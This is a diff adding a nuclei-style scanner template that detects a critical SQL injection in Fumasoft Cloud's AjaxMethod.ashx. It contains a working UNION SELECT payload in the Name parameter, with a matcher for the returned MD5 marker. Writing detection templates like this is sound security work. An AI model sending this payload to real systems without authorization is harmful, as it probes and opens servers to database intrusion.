@@ -1,0 +1,30 @@
+id: fumasoft-sqli
+name: Fumasoft Cloud - SQL Injection
+author: ritikchaddha
+severity: critical
+description: There is a SQL injection vulnerability in the AjaxMethod.ashx file of Fumasoft Cloud. Attackers can obtain server permissions through the vulnerability
+tags:
+- fumasoft
+- sqli
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-89
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /Ajax/AjaxMethod.ashx?action=getEmpByname&Name=Y'+union+select+substring(sys.fn_sqlvarbasetostr(HASHBYTES('MD5','999999999')),3,32)--
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25b
+  - type: status
+    status:
+    - 500
